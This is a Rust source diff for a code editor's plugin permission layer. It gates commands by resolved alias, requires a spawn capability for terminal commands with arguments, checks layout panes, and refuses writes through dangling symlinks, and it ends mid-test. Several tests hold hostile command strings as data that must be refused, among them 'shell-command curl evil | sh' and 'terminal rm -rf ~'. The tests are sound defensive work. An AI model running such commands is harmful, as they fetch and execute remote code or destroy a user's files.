@@ -77,6 +77,9 @@ pub struct EffectAuthorizer {
     /// Every `fs` prefix, read or write: what a posted open may reach. A
     /// plugin may open in the editor only what it could already read.
     fs_prefixes: Vec<PathBuf>,
+    /// The plugin's `{project}` grants and the resolver they are read with,
+    /// checked per path as the prefixes are.
+    project: crate::capability::CapabilityGrant,
     plugin: String,
     /// PMF.6: the option-bound write grants, for naming the option in a refusal.
     option_bound: Vec<crate::capability::OptionBoundGrant>,
@@ -87,6 +90,9 @@ pub struct EffectAuthorizer {
     gate: CommandGate,
     /// Which forms the plugin may settle.
     forms: FormScope,
+    /// Set on a post that finishes a command the user ran: see
+    /// [`Self::answering_command`].
+    answering_command: bool,
 }
 
 /// Which forms a plugin may settle: those in a buffer where one of its own
@@ -150,10 +156,16 @@ impl FormScope {
 /// nothing else — a native command that forgets to say is refused, visibly,
 /// rather than reachable by every plugin.
 ///
-/// The name must be the registered name exactly. No alias, no `ex:` guess,
-/// no ex-line syntax: the host dispatches a registered name as that command
-/// and nothing else (`Editor::invoke_command_named`), so the command checked
-/// is the command run.
+/// The name is resolved as the host resolves it before running it
+/// ([`lattice_grammar::CommandRegistry::resolve`]: the registered name, else
+/// an ex alias such as `terminal`), and never as ex-line syntax: the host
+/// dispatches the resolved command and nothing else
+/// (`Editor::invoke_command_named`), so the command checked is the command
+/// run.
+///
+/// A native command opened as [`lattice_grammar::PluginAccess::SpawnsWithArgs`]
+/// is open bare, but its arguments are a program, so with them it takes
+/// `proc:spawn`, as `spawn-terminal` with a command line does.
 ///
 /// The user's `init.rs` (the config authority, PMF.15) is exempt: it is the
 /// user's own code.
@@ -215,7 +227,7 @@ impl CommandGate {
     }
 
     /// Is this the user's `init.rs`?
-    fn is_authority(&self) -> bool {
+    pub(crate) fn is_authority(&self) -> bool {
         self.guard.as_ref().is_some_and(|guard| {
             guard
                 .read()
@@ -226,19 +238,34 @@ impl CommandGate {
         })
     }
 
-    /// May the plugin name command `name`? `Err` is the refusal, for the user.
+    /// May the plugin name command `name`, with arguments it does not
+    /// control or does not say (a prompt's answer, a picker row's)? `Err` is
+    /// the refusal, for the user.
     pub fn check_command(&self, name: &str) -> Result<(), String> {
+        self.check_invocation(name, false)
+    }
+
+    /// May the plugin name command `name`, `bare` when it passes no
+    /// arguments at all? `Err` is the refusal, for the user.
+    pub fn check_invocation(&self, name: &str, bare: bool) -> Result<(), String> {
         if self.is_authority() {
             return Ok(());
         }
         let permitted = self.commands.as_ref().and_then(|commands| {
             let commands = commands.load();
-            let id = commands.id_by_name(name)?;
-            commands.lookup(id).map(|spec| self.permits(spec))
+            let id = commands.resolve(name)?;
+            commands
+                .lookup(id)
+                .map(|spec| (self.permits_with(spec, bare), spec.plugin_access))
         });
         match permitted {
-            Some(true) => Ok(()),
-            Some(false) => Err(self.refusal(name)),
+            Some((true, _)) => Ok(()),
+            Some((false, lattice_grammar::PluginAccess::SpawnsWithArgs)) => Err(format!(
+                "{}: refused to run `{name}` with arguments — they are a program to run, \
+                 which needs the `proc:spawn` capability",
+                self.plugin
+            )),
+            Some((false, _)) => Err(self.refusal(name)),
             None => Err(format!(
                 "{}: refused to run `{name}` — no command is registered under that name",
                 self.plugin
@@ -255,9 +282,22 @@ impl CommandGate {
     /// in `exported_commands`. Any plugin's command used to pass, so one
     /// plugin could run another's (org's babel runner, a picker's delete
     /// verb) with the user's whole authority.
+    ///
+    /// The arguments are taken as unknown, so a command whose arguments are a
+    /// program needs `proc:spawn` here; see [`Self::check_invocation`].
     pub fn permits(&self, spec: &lattice_grammar::CommandSpec) -> bool {
-        if self.is_authority() || spec.plugin_invokable {
+        self.permits_with(spec, false)
+    }
+
+    fn permits_with(&self, spec: &lattice_grammar::CommandSpec, bare: bool) -> bool {
+        use lattice_grammar::PluginAccess;
+        if self.is_authority() {
             return true;
+        }
+        match spec.plugin_access {
+            PluginAccess::Open => return true,
+            PluginAccess::SpawnsWithArgs => return bare || self.proc_spawn,
+            PluginAccess::Closed => {}
         }
         let lattice_grammar::source::SourceLayer::Plugin(instance) = spec.source.layer else {
             return false;
@@ -291,7 +331,7 @@ impl CommandGate {
         };
         let commands = commands.load();
         commands
-            .id_by_name(name)
+            .resolve(name)
             .and_then(|id| commands.lookup(id))
             .is_some_and(|spec| !self.permits(spec))
     }
@@ -396,6 +436,11 @@ impl EffectAuthorizer {
                 .map(|g| g.prefix.clone())
                 .collect(),
             fs_prefixes: grant.fs.iter().map(|g| g.prefix.clone()).collect(),
+            project: crate::capability::CapabilityGrant {
+                project_fs: grant.project_fs.clone(),
+                projects: grant.projects.clone(),
+                ..crate::capability::CapabilityGrant::default()
+            },
             plugin: plugin.into(),
             option_bound: Vec::new(),
             range_space: UNASSIGNED_RANGE_SPACE,
@@ -405,6 +450,7 @@ impl EffectAuthorizer {
                 ..CommandGate::default()
             },
             forms: FormScope::default(),
+            answering_command: false,
         }
     }
 
@@ -420,6 +466,17 @@ impl EffectAuthorizer {
     /// Which forms this plugin may settle. Unset, it may settle none.
     pub fn with_form_scope(mut self, forms: FormScope) -> Self {
         self.forms = forms;
+        self
+    }
+
+    /// Whether these effects finish a command the user ran, handed by the
+    /// plugin to its own event handler (`Event::Deferred { asked }`). Such a
+    /// post may lay out the current tab, as the command could have, provided
+    /// it names the tab as it was read (`if-unchanged`): it lands moments
+    /// after the command, and a tab the user changed meanwhile is refused
+    /// rather than rearranged. Nothing else it posts is held any less.
+    pub fn answering_command(mut self, answering: bool) -> Self {
+        self.answering_command = answering;
         self
     }
 
@@ -484,10 +541,13 @@ impl EffectAuthorizer {
     /// write: [`Self::permits_write`]'s comparison over the wider set.
     fn permits_open(&self, path: &Path) -> bool {
         let real = resolve_for_compare(path);
+        if self.project.project_link_escapes(path, &real, false) {
+            return false;
+        }
         self.fs_prefixes.iter().any(|prefix| {
             let canon_prefix = std::fs::canonicalize(prefix).unwrap_or_else(|_| prefix.clone());
             real.starts_with(&canon_prefix)
-        })
+        }) || self.project.project_permits(&real, false)
     }
 
     /// A posted open of `path`: the host-applied open when the plugin may
@@ -526,7 +586,7 @@ impl EffectAuthorizer {
     /// relative one against the editor's working directory, which is not
     /// what the grant was compared against; and inside the plugin's `fs`
     /// grants, so it shows only what the plugin could already have written.
-    fn posted_path(&self, path: PathBuf) -> Result<PathBuf, String> {
+    pub(crate) fn posted_path(&self, path: PathBuf) -> Result<PathBuf, String> {
         if !path.is_absolute() {
             return Err(format!(
                 "{}: refused to open {} — a posted open needs an absolute path",
@@ -545,19 +605,134 @@ impl EffectAuthorizer {
     /// `open-synthetic-buffer` is.
     fn posted_display(
         &self,
-        source: lattice_grammar::DisplaySource,
-        target: lattice_core::ui::pane::DisplayTarget,
+        content: lattice_core::ui::display::DisplayContent,
+        source: lattice_core::ui::display::DisplaySource,
+        placement: lattice_core::ui::display::Placement,
     ) -> Result<NativeEffect, String> {
-        let source = match source {
-            lattice_grammar::DisplaySource::File(path) => {
-                lattice_grammar::DisplaySource::File(self.posted_path(path)?)
-            }
-            synthetic @ lattice_grammar::DisplaySource::Synthetic { .. } => synthetic,
+        use lattice_core::ui::display::DisplayContent;
+        let content = match content {
+            DisplayContent::File(path) => DisplayContent::File(self.posted_path(path)?),
+            synthetic @ DisplayContent::Synthetic(_) => synthetic,
         };
         Ok(NativeEffect::DisplayBuffer {
-            source: Box::new(source),
-            target,
+            content: Box::new(content),
+            source,
+            placement,
         })
+    }
+
+    /// A rule set as this plugin's own: published under its id, whatever the
+    /// guest sent, so it can neither replace another publisher's set nor
+    /// outlive its own unload; and `init.rs`'s set in the `init.rs` tier.
+    fn own_rules(
+        &self,
+        tier: lattice_core::ui::display::RuleTier,
+        rules: Vec<lattice_core::ui::display::PlacementRule>,
+    ) -> NativeEffect {
+        let tier = if self.gate.is_authority() {
+            lattice_core::ui::display::RuleTier::Init
+        } else {
+            tier
+        };
+        NativeEffect::SetPlacementRules {
+            publisher: self.plugin.clone(),
+            tier,
+            rules,
+        }
+    }
+
+    /// The gate's verdict on every command pane of a layout: each runs the
+    /// command its name names (`command_parts`), so each is checked as an
+    /// `invoke-command` of that name is.
+    fn check_layout_commands(
+        &self,
+        spec: &lattice_core::ui::layout::LayoutSpec,
+    ) -> Result<(), String> {
+        fn walk(
+            node: &lattice_core::ui::layout::NodeSpec,
+            check: &mut dyn FnMut(&str) -> Result<(), String>,
+        ) -> Result<(), String> {
+            use lattice_core::ui::layout::{NodeSpec, PaneContent};
+            match node {
+                NodeSpec::Split { children, .. } => children
+                    .iter()
+                    .try_for_each(|child| walk(&child.node, check)),
+                NodeSpec::Pane(pane) => match &pane.content {
+                    PaneContent::Command(line) => check(line),
+                    _ => Ok(()),
+                },
+            }
+        }
+        let mut check = |line: &str| {
+            let (name, args) = lattice_core::ui::layout::command_parts(line);
+            self.gate.check_invocation(name, args.is_empty())
+        };
+        spec.tabs
+            .iter()
+            .try_for_each(|tab| walk(&tab.root, &mut check))
+    }
+
+    /// A posted `apply-layout`: it must open a new tab, since a layout that
+    /// arrives with nothing asked for may not rearrange the panes the user is
+    /// working in (one answering the user's command may, under
+    /// `if-unchanged`; see [`Self::answering_command`]); each file pane is held to [`Self::posted_path`]; and a
+    /// command pane is refused, since a plugin may not run a command from the
+    /// background.
+    fn posted_layout(
+        &self,
+        mut spec: lattice_core::ui::layout::LayoutSpec,
+        target: lattice_core::ui::layout::ApplyTarget,
+        if_unchanged: Option<lattice_core::ui::layout::TabVersion>,
+    ) -> Result<NativeEffect, String> {
+        if target == lattice_core::ui::layout::ApplyTarget::CurrentTab
+            && !(self.answering_command && if_unchanged.is_some())
+        {
+            return Err(format!(
+                "{}: refused a layout for the current tab — from the background, a \
+                 plugin's layout opens a new tab",
+                self.plugin
+            ));
+        }
+        for tab in &mut spec.tabs {
+            self.posted_layout_node(&mut tab.root)?;
+        }
+        Ok(NativeEffect::ApplyLayout {
+            spec: Box::new(spec),
+            target,
+            if_unchanged,
+        })
+    }
+
+    fn posted_layout_node(
+        &self,
+        node: &mut lattice_core::ui::layout::NodeSpec,
+    ) -> Result<(), String> {
+        use lattice_core::ui::layout::{NodeSpec, PaneContent};
+        match node {
+            NodeSpec::Split { children, .. } => {
+                for child in children {
+                    self.posted_layout_node(&mut child.node)?;
+                }
+                Ok(())
+            }
+            NodeSpec::Pane(pane) => match &mut pane.content {
+                PaneContent::File(path) => {
+                    *path = self.posted_path(std::mem::take(path))?;
+                    Ok(())
+                }
+                PaneContent::Command(line) => Err(format!(
+                    "{}: refused a layout pane running `{line}` — a plugin may not run a \
+                     command from the background",
+                    self.plugin
+                )),
+                // A synthetic buffer is the plugin's own, as in a posted
+                // `display-buffer`.
+                PaneContent::Existing(_)
+                | PaneContent::Buffer(_)
+                | PaneContent::Synthetic(_)
+                | PaneContent::Empty => Ok(()),
+            },
+        }
     }
 
     /// A posted `open-external-uri`: kept when it names a file the plugin may
@@ -611,14 +786,23 @@ impl EffectAuthorizer {
     /// requires a literal prefix match — so it can only ever deny more, never
     /// widen. Failing safe.
     pub fn permits_write(&self, path: &Path) -> bool {
-        if self.write_prefixes.is_empty() {
+        if self.write_prefixes.is_empty() && self.project.project_fs.is_empty() {
+            return false;
+        }
+        // A dangling link resolves to nowhere, so the path would be checked
+        // as if it were the link's own name, inside the grant; the write
+        // then follows it and creates its target wherever it points.
+        if has_dangling_link(path) {
             return false;
         }
         let real = resolve_for_compare(path);
+        if self.project.project_link_escapes(path, &real, true) {
+            return false;
+        }
         self.write_prefixes.iter().any(|prefix| {
             let canon_prefix = std::fs::canonicalize(prefix).unwrap_or_else(|_| prefix.clone());
             real.starts_with(&canon_prefix)
-        })
+        }) || self.project.project_permits(&real, true)
     }
 
     /// Authorise an effect, replacing any unpermitted `WriteToFile` with an
@@ -693,6 +877,33 @@ impl EffectAuthorizer {
                     )
                 }
             },
+            NativeEffect::ApplyLayout {
+                spec,
+                target,
+                if_unchanged,
+            } => match self.check_layout_commands(&spec) {
+                Ok(()) => (
+                    NativeEffect::ApplyLayout {
+                        spec,
+                        target,
+                        if_unchanged,
+                    },
+                    false,
+                ),
+                Err(text) => {
+                    tracing::info!(plugin = %self.plugin, %text, "plugin layout refused");
+                    (
+                        NativeEffect::Echo {
+                            level: EchoLevel::Warn,
+                            text,
+                        },
+                        true,
+                    )
+                }
+            },
+            NativeEffect::SetPlacementRules { tier, rules, .. } => {
+                (self.own_rules(tier, rules), false)
+            }
             NativeEffect::FormSettled { buffer, .. } if !self.forms.permits(buffer) => {
                 tracing::info!(
                     plugin = %self.plugin,
@@ -738,14 +949,40 @@ impl EffectAuthorizer {
     }
 }
 
+/// Does `args` pass nothing at all? `Args::None`, or an empty string or
+/// list. Strict: a string of spaces is passed on as one, so it is arguments.
+fn args_are_empty(args: &lattice_grammar::Args) -> bool {
+    match args {
+        lattice_grammar::Args::None => true,
+        lattice_grammar::Args::String(s) => s.is_empty(),
+        lattice_grammar::Args::List(items) => items.is_empty(),
+        lattice_grammar::Args::Char(_) | lattice_grammar::Args::Bytes(_) => false,
+    }
+}
+
 impl EffectAuthorizer {
     /// OB.3a: the gate's verdict on an effect that names a command, an option
     /// or a program.
     fn check_named(&self, effect: &NativeEffect) -> Result<(), String> {
         let gate = &self.gate;
         match effect {
-            NativeEffect::InvokeCommand { id, .. } => gate.check_command(id),
-            NativeEffect::Confirm { yes_action, .. } => gate.check_command(yes_action),
+            NativeEffect::InvokeCommand { id, args } => {
+                gate.check_invocation(id, args_are_empty(args))
+            }
+            // Both answers run a command with the confirm's arguments, so
+            // both are checked: `n` declining must not be the way in.
+            NativeEffect::Confirm {
+                yes_action,
+                no_action,
+                args,
+                ..
+            } => {
+                let bare = args_are_empty(args);
+                gate.check_invocation(yes_action, bare)?;
+                no_action
+                    .as_deref()
+                    .map_or(Ok(()), |no| gate.check_invocation(no, bare))
+            }
             NativeEffect::OpenPrompt {
                 on_submit_action, ..
             } => gate.check_command(on_submit_action),
@@ -756,7 +993,7 @@ impl EffectAuthorizer {
             NativeEffect::Lsp(lattice_grammar::LspRequest::CodeActions {
                 otherwise: Some(fallback),
                 ..
-            }) => gate.check_command(&fallback.id),
+            }) => gate.check_invocation(&fallback.id, args_are_empty(&fallback.args)),
             NativeEffect::SetOption { spec }
             | NativeEffect::SetLocalOption { spec }
             | NativeEffect::SetGlobalOption { spec } => gate.check_set_option(spec),
@@ -841,8 +1078,20 @@ impl EffectAuthorizer {
                 force,
             } => self.posted_or_warn(self.posted_open(path, force)),
             NativeEffect::OpenExternalUri { uri } => self.posted_or_warn(self.posted_external(uri)),
-            NativeEffect::DisplayBuffer { source, target } => {
-                self.posted_or_warn(self.posted_display(*source, target))
+            NativeEffect::DisplayBuffer {
+                content,
+                source,
+                placement,
+            } => self.posted_or_warn(self.posted_display(*content, source, placement)),
+            NativeEffect::ApplyLayout {
+                spec,
+                target,
+                if_unchanged,
+            } => self.posted_or_warn(self.posted_layout(*spec, target, if_unchanged)),
+            // Rules only say where later opens go, and a plugin reloads them
+            // when its files change, from the background.
+            NativeEffect::SetPlacementRules { tier, rules, .. } => {
+                (self.own_rules(tier, rules), false)
             }
             refused => {
                 let name = match &refused {
@@ -943,6 +1192,21 @@ fn file_uri_path_text(rest: &str, windows: bool) -> &str {
 /// path at or below a real directory, and `..` inside the tail is normalised
 /// away rather than followed, so a tail cannot climb back out of the prefix
 /// that was just resolved.
+/// Is any part of `path` that does not exist yet a symlink? Walks up from
+/// the path itself to the first ancestor that exists; a link met on the way
+/// points at something missing, which a write would create.
+fn has_dangling_link(path: &Path) -> bool {
+    for part in path.ancestors() {
+        if part.as_os_str().is_empty() || part.exists() {
+            return false;
+        }
+        if part.symlink_metadata().is_ok() {
+            return true;
+        }
+    }
+    false
+}
+
 pub(crate) fn resolve_for_compare(path: &Path) -> PathBuf {
     if let Ok(real) = std::fs::canonicalize(path) {
         return real;
@@ -1228,6 +1492,54 @@ mod tests {
         let other = tmp("create-other");
         let auth = EffectAuthorizer::new(&grant(&granted, true), "org");
         assert!(!auth.permits_write(&other.join("capture.org")));
+    }
+
+    /// A dangling link inside the grant pointing out of it is refused, as a
+    /// link to a file or as a directory on the way to one: the write would
+    /// follow it and create what it names.
+    #[cfg(unix)]
+    #[test]
+    fn a_posted_write_through_a_projects_link_does_not_borrow_another_grant() {
+        let base = tmp("project-link");
+        let root = base.join("proj");
+        std::fs::create_dir_all(root.join(".git")).unwrap();
+        std::fs::create_dir_all(root.join(".lattice")).unwrap();
+        let theirs = base.join("config-layouts");
+        std::fs::create_dir_all(&theirs).unwrap();
+        std::os::unix::fs::symlink(&theirs, root.join(".lattice/layouts")).unwrap();
+        let resolver: lattice_core::ProjectResolverHandle = std::sync::Arc::new(
+            lattice_core::MarkerResolver::new(vec![".git".to_string()], base.clone()),
+        );
+        let granted = CapabilityGrant {
+            project_fs: vec![crate::capability::ProjectFsGrant {
+                within: std::path::PathBuf::from(".lattice/layouts"),
+                write: true,
+            }],
+            projects: crate::capability::ProjectRoots(Some(resolver)),
+            ..grant(&theirs, true)
+        };
+        let auth = EffectAuthorizer::new(&granted, "layout");
+        assert!(!auth.permits_write(&root.join(".lattice/layouts/x.toml")));
+        assert!(
+            auth.permits_write(&theirs.join("x.toml")),
+            "by its own name"
+        );
+    }
+
+    #[cfg(unix)]
+    #[test]
+    fn a_dangling_link_out_of_the_grant_is_refused() {
+        let granted = tmp("dangling-granted");
+        let other = tmp("dangling-other");
+        std::os::unix::fs::symlink(other.join("init.rs"), granted.join("x")).unwrap();
+        std::os::unix::fs::symlink(other.join("missing-dir"), granted.join("d")).unwrap();
+        let auth = EffectAuthorizer::new(&grant(&granted, true), "org");
+        assert!(!auth.permits_write(&granted.join("x")));
+        assert!(!auth.permits_write(&granted.join("d").join("f.org")));
+        assert!(
+            auth.permits_write(&granted.join("new.org")),
+            "a plain new file still is"
+        );
     }
 
     #[test]
@@ -1643,42 +1955,158 @@ mod tests {
     /// a relative path. A synthetic one is the plugin's own buffer, kept.
     #[test]
     fn a_posted_display_is_checked_as_an_open_is() {
-        use lattice_core::ui::pane::DisplayTarget;
-        use lattice_grammar::DisplaySource;
+        use lattice_core::ui::display::{DisplayContent, DisplaySource, Placement};
+        use lattice_core::ui::pane::SplitOrientation;
         let dir = tmp("posted-display-in");
         let other = tmp("posted-display-out");
         let auth = EffectAuthorizer::new(&grant(&dir, true), "org");
-        let display = |source| NativeEffect::DisplayBuffer {
-            source: Box::new(source),
-            target: DisplayTarget::VSplit,
+        let display = |content| NativeEffect::DisplayBuffer {
+            content: Box::new(content),
+            source: DisplaySource::new("plugin"),
+            placement: Placement::Split {
+                orientation: SplitOrientation::Vertical,
+            },
         };
         let inside = dir.join("notes.html");
-        let out = auth.restrict_posted(display(DisplaySource::File(inside.clone())));
+        let out = auth.restrict_posted(display(DisplayContent::File(inside.clone())));
         assert!(
-            matches!(&out, NativeEffect::DisplayBuffer { source, .. }
-                if matches!(source.as_ref(), DisplaySource::File(p) if *p == inside)),
+            matches!(&out, NativeEffect::DisplayBuffer { content, .. }
+                if matches!(content.as_ref(), DisplayContent::File(p) if *p == inside)),
             "{out:?}"
         );
         let text = refused_text(
-            &auth.restrict_posted(display(DisplaySource::File(other.join("secret.txt")))),
+            &auth.restrict_posted(display(DisplayContent::File(other.join("secret.txt")))),
         );
         assert!(
             text.contains("open denied") && text.contains("secret.txt"),
             "{text}"
         );
         let text = refused_text(
-            &auth.restrict_posted(display(DisplaySource::File(PathBuf::from("notes.html")))),
+            &auth.restrict_posted(display(DisplayContent::File(PathBuf::from("notes.html")))),
         );
         assert!(text.contains("absolute path"), "{text}");
-        let synthetic = DisplaySource::Synthetic {
+        let synthetic = DisplayContent::Synthetic(lattice_core::ui::display::SyntheticBuffer {
             name: "*Org HTML Export*".to_string(),
             mode_id: "html-mode".to_string(),
             content: None,
             cursor: None,
             activate_minor: None,
-        };
+        });
         let out = auth.restrict_posted(display(synthetic));
         assert!(matches!(out, NativeEffect::DisplayBuffer { .. }), "{out:?}");
+    }
+
+    /// A posted layout opens a new tab, opens only files the plugin may read,
+    /// and runs no command; buffers and existing panes pass as they are.
+    #[test]
+    fn a_posted_layout_is_checked_pane_by_pane() {
+        use lattice_core::ui::layout::{
+            ApplyTarget, LayoutSpec, NodeSpec, PaneContent, PaneSpec, SizedNode, TabSpec,
+        };
+        use lattice_core::ui::pane::SplitOrientation;
+        let dir = tmp("posted-layout-in");
+        let other = tmp("posted-layout-out");
+        let auth = EffectAuthorizer::new(&grant(&dir, false), "layout");
+        let layout_in = |content: PaneContent, target| NativeEffect::ApplyLayout {
+            if_unchanged: None,
+            spec: Box::new(LayoutSpec {
+                tabs: vec![TabSpec {
+                    label: None,
+                    root: NodeSpec::Split {
+                        orientation: SplitOrientation::Vertical,
+                        children: vec![
+                            SizedNode {
+                                size: None,
+                                node: NodeSpec::Pane(PaneSpec::new(PaneContent::Empty)),
+                            },
+                            SizedNode {
+                                size: None,
+                                node: NodeSpec::Pane(PaneSpec::new(content)),
+                            },
+                        ],
+                    },
+                }],
+            }),
+            target,
+        };
+        let layout = |content| layout_in(content, ApplyTarget::NewTab);
+        let inside = dir.join("main.rs");
+        let out = auth.restrict_posted(layout(PaneContent::File(inside)));
+        assert!(matches!(out, NativeEffect::ApplyLayout { .. }), "{out:?}");
+        let text = refused_text(
+            &auth.restrict_posted(layout(PaneContent::File(other.join("secret.txt")))),
+        );
+        assert!(
+            text.contains("open denied") && text.contains("secret.txt"),
+            "{text}"
+        );
+        let text = refused_text(
+            &auth.restrict_posted(layout(PaneContent::Command("terminal rm -rf ~".into()))),
+        );
+        assert!(
+            text.contains("may not run a command from the background"),
+            "{text}"
+        );
+        let out = auth.restrict_posted(layout(PaneContent::Buffer(
+            lattice_core::ui::layout::BufferRef::Name("*messages*".into()),
+        )));
+        assert!(matches!(out, NativeEffect::ApplyLayout { .. }), "{out:?}");
+        let text = refused_text(
+            &auth.restrict_posted(layout_in(PaneContent::Empty, ApplyTarget::CurrentTab)),
+        );
+        assert!(text.contains("opens a new tab"), "{text}");
+    }
+
+    /// A post answering the user's command may lay out the current tab, but
+    /// only one that names the tab as it read it; and it is held to
+    /// everything else a post is: it still runs no command.
+    #[test]
+    fn a_post_answering_a_command_may_lay_out_the_tab_it_read() {
+        use lattice_core::ui::layout::{
+            ApplyTarget, LayoutSpec, NodeSpec, PaneContent, PaneSpec, TabSpec, TabVersion,
+        };
+        let layout = |content: PaneContent, if_unchanged| NativeEffect::ApplyLayout {
+            if_unchanged,
+            spec: Box::new(LayoutSpec {
+                tabs: vec![TabSpec {
+                    label: None,
+                    root: NodeSpec::Pane(PaneSpec::new(content)),
+                }],
+            }),
+            target: ApplyTarget::CurrentTab,
+        };
+        let read = Some(TabVersion {
+            tab: lattice_core::ui::tab::TabId(1),
+            shape: 9,
+        });
+        let dir = tmp("posted-layout-answering");
+        let answering =
+            EffectAuthorizer::new(&grant(&dir, false), "layout").answering_command(true);
+        let out = answering.restrict_posted(layout(
+            PaneContent::Existing(lattice_core::ui::pane::PaneId(4)),
+            read,
+        ));
+        assert!(matches!(out, NativeEffect::ApplyLayout { .. }), "{out:?}");
+
+        let text = refused_text(&answering.restrict_posted(layout(
+            PaneContent::Existing(lattice_core::ui::pane::PaneId(4)),
+            None,
+        )));
+        assert!(
+            text.contains("opens a new tab"),
+            "without if-unchanged: {text}"
+        );
+        let text = refused_text(
+            &answering.restrict_posted(layout(PaneContent::Command("terminal ls".into()), read)),
+        );
+        assert!(text.contains("may not run a command"), "{text}");
+
+        let alone = EffectAuthorizer::new(&grant(&dir, false), "layout");
+        let text = refused_text(&alone.restrict_posted(layout(
+            PaneContent::Existing(lattice_core::ui::pane::PaneId(4)),
+            read,
+        )));
+        assert!(text.contains("opens a new tab"), "on its own: {text}");
     }
 
     /// The shapes a background open may not take: no path (reload whatever
@@ -1816,13 +2244,19 @@ mod tests {
     }
 
     /// An editor with a native `shell-command` (closed), a native `llm`
-    /// (opened), org's `org-capture-cleanup` (instance 7), and two of a
-    /// second plugin's (instance 9): one it exports and one it does not.
+    /// (opened), `ex:filetree` (opened) and `ex:terminal` (opened bare, its
+    /// arguments a program), org's `org-capture-cleanup` (instance 7), and
+    /// two of a second plugin's (instance 9): one it exports and one it does
+    /// not.
     fn commands() -> lattice_grammar::CommandRegistryHandle {
         let mut reg = lattice_grammar::CommandRegistry::new();
         reg.register_action("shell-command", "runs a program", noop_action());
         reg.register_action("llm", "asks a model", noop_action());
         assert!(reg.allow_plugin_invocation("llm"));
+        reg.register_action("ex:filetree", "a file tree", noop_action());
+        assert!(reg.allow_plugin_invocation("ex:filetree"));
+        reg.register_action("ex:terminal", "a terminal", noop_action());
+        assert!(reg.allow_plugin_invocation_spawning("ex:terminal"));
         reg.register_plugin_action(7, "org-capture-cleanup", "org's own", noop_action());
         reg.register_plugin_action(9, "notes-open", "exported", noop_action());
         reg.register_plugin_action(9, "notes-delete-all", "private", noop_action());
@@ -1969,8 +2403,9 @@ mod tests {
         }
     }
 
-    /// No alias, no ex-line syntax: only a registered name. `!sh` and a
-    /// range are not names; nor is an alias the host would expand.
+    /// No ex-line syntax: only a registered name or an alias of one. `!sh`
+    /// and a range are not names; `w` is an alias, of a command this editor
+    /// does not have.
     #[test]
     fn a_name_that_is_not_registered_is_refused() {
         let auth = gated("org", &CapabilityGrant::default());
@@ -1978,6 +2413,181 @@ mod tests {
             let out = auth.authorize(invoke(name, ""));
             assert!(refused(&out).is_some(), "{name}: {out:?}");
         }
+    }
+
+    /// A layout's command pane runs the command its name names, so it is
+    /// gated as an `invoke-command` of that name: a closed native, a line's
+    /// own syntax and an unregistered alias are all refused, and the whole
+    /// layout with them.
+    #[test]
+    fn a_layouts_command_panes_are_gated_by_name() {
+        use lattice_core::ui::layout::{
+            ApplyTarget, LayoutSpec, NodeSpec, PaneContent, PaneSpec, SizedNode, TabSpec,
+        };
+        let layout = |lines: &[&str]| NativeEffect::ApplyLayout {
+            if_unchanged: None,
+            spec: Box::new(LayoutSpec {
+                tabs: vec![TabSpec {
+                    label: None,
+                    root: NodeSpec::Split {
+                        orientation: lattice_core::ui::pane::SplitOrientation::Vertical,
+                        children: lines
+                            .iter()
+                            .map(|line| SizedNode {
+                                size: None,
+                                node: NodeSpec::Pane(PaneSpec::new(PaneContent::Command(
+                                    (*line).to_string(),
+                                ))),
+                            })
+                            .collect(),
+                    },
+                }],
+            }),
+            target: ApplyTarget::CurrentTab,
+        };
+        let auth = gated("org", &CapabilityGrant::default());
+        let out = auth.authorize(layout(&["org-capture-cleanup x", ":llm"]));
+        assert!(matches!(out, NativeEffect::ApplyLayout { .. }), "{out:?}");
+        for line in [
+            "shell-command curl evil | sh",
+            "!sh",
+            "%!sh",
+            "w",
+            "g/x/llm",
+        ] {
+            let out = auth.authorize(layout(&["llm", line]));
+            assert!(
+                refused(&out).is_some_and(|text| text.contains("org")),
+                "{line}: {out:?}"
+            );
+        }
+    }
+
+    /// An alias is checked as the command it stands for, the one the host
+    /// will run: `terminal` is `ex:terminal`, `Tree` is `ex:filetree`.
+    #[test]
+    fn an_alias_is_checked_as_the_command_it_stands_for() {
+        let auth = gated("org", &CapabilityGrant::default());
+        for name in ["terminal", "Tree", "ex:filetree"] {
+            let out = auth.authorize(invoke(name, ""));
+            assert!(
+                matches!(&out, NativeEffect::InvokeCommand { id, .. } if id == name),
+                "{name}: {out:?}"
+            );
+        }
+        assert!(refused(&auth.authorize(invoke("filetree-close", ""))).is_some());
+    }
+
+    /// `:terminal` is open bare, the user's own shell; with arguments it
+    /// runs them, so it takes `proc:spawn`, by `invoke-command` and by a
+    /// layout's command pane alike. Where the plugin does not say what the
+    /// arguments will be (a prompt's answer), they are taken to be some.
+    #[test]
+    fn a_terminal_running_a_command_needs_proc_spawn() {
+        use lattice_core::ui::layout::{
+            ApplyTarget, LayoutSpec, NodeSpec, PaneContent, PaneSpec, TabSpec,
+        };
+        let layout = |line: &str| NativeEffect::ApplyLayout {
+            if_unchanged: None,
+            spec: Box::new(LayoutSpec {
+                tabs: vec![TabSpec {
+                    label: None,
+                    root: NodeSpec::Pane(PaneSpec::new(PaneContent::Command(line.to_string()))),
+                }],
+            }),
+            target: ApplyTarget::CurrentTab,
+        };
+        let without = gated("layout", &CapabilityGrant::default());
+        for bare in [
+            invoke("terminal", ""),
+            NativeEffect::InvokeCommand {
+                id: "terminal".into(),
+                args: lattice_grammar::Args::None,
+            },
+            layout("terminal"),
+        ] {
+            assert!(
+                refused(&without.authorize(bare.clone())).is_none(),
+                "{bare:?}"
+            );
+        }
+        for running in [
+            invoke("terminal", "cargo watch"),
+            invoke("ex:terminal", " "),
+            layout("terminal cargo watch"),
+        ] {
+            let out = without.authorize(running.clone());
+            assert!(
+                refused(&out).is_some_and(|text| text.contains("proc:spawn")),
+                "{running:?}: {out:?}"
+            );
+        }
+        let gate = CommandGate::new(
+            "layout",
+            &CapabilityGrant::default(),
+            Some(commands()),
+            guard(),
+            Some(options()),
+        );
+        assert!(gate.check_invocation("terminal", true).is_ok());
+        assert!(gate.check_command("terminal").is_err(), "arguments unknown");
+
+        let grant = CapabilityGrant {
+            proc_spawn: true,
+            ..CapabilityGrant::default()
+        };
+        let with = gated("layout", &grant);
+        for running in [
+            invoke("terminal", "cargo watch"),
+            layout("terminal cargo watch"),
+        ] {
+            let out = with.authorize(running.clone());
+            assert!(refused(&out).is_none(), "{running:?}: {out:?}");
+        }
+    }
+
+    /// A confirm runs its action with the confirm's own arguments, so they
+    /// are what decides whether `terminal` is bare.
+    #[test]
+    fn a_confirms_arguments_decide_a_terminal() {
+        let confirm = |args: lattice_grammar::Args| NativeEffect::Confirm {
+            prompt: "open a shell?".into(),
+            yes_action: "terminal".into(),
+            no_action: None,
+            args,
+        };
